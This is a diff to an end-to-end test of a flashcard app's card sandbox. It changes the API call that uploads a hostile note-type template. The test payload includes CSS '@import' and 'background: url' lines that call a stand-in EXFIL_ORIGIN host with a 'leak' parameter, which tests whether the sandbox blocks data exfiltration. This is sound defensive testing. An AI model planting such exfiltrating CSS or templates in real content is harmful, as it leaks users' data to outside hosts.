@@ -325,31 +325,26 @@ test.describe("Card sandbox zero-exfiltration & media capability revocation (#13
     await signIn(page, server.origin, ADMIN_EMAIL, ADMIN_PASSWORD);
     const basic = await readBasicNoteType(page, server.origin);
 
-    const updateRes = await page.request.post(`${server.origin}/api/collection/commands`, {
-      headers: { origin: server.origin },
-      data: {
-        schemaVersion: 1,
-        operationId: "e2e-sandbox-hostile-template",
-        collectionId: basic.collectionId,
-        command: {
-          type: "note_type.update",
-          payload: {
-            id: basic.noteTypeId,
-            css: `@import url("${EXFIL_ORIGIN}/note-type-css?leak=static"); .card { background: url("${EXFIL_ORIGIN}/note-type-css-bg?leak=static"); }`,
-            cardTemplates: [
-              {
-                id: basic.template.id,
-                name: basic.template.name,
-                ordinal: basic.template.ordinal,
-                frontTemplate: hostileFrontTemplate(server.origin),
-                backTemplate: basic.template.backTemplate,
-                deckOverrideId: basic.template.deckOverrideId,
-              },
-            ],
-          },
+    const updateRes = await page.request.patch(
+      `${server.origin}/api/collection/note-types/${basic.noteTypeId}`,
+      {
+        headers: { origin: server.origin },
+        data: {
+          css: `@import url("${EXFIL_ORIGIN}/note-type-css?leak=static"); .card { background: url("${EXFIL_ORIGIN}/note-type-css-bg?leak=static"); }`,
+          cardTemplates: [
+            {
+              id: basic.template.id,
+              name: basic.template.name,
+              ordinal: basic.template.ordinal,
+              frontTemplate: hostileFrontTemplate(server.origin),
+              backTemplate: basic.template.backTemplate,
+              deckOverrideId: basic.template.deckOverrideId,
+            },
+          ],
+          operationId: "e2e-sandbox-hostile-template",
         },
       },
-    });
+    );
     expect(updateRes.status()).toBe(200);
 
     const noteRes = await page.request.post(`${server.origin}/api/collection/notes`, {
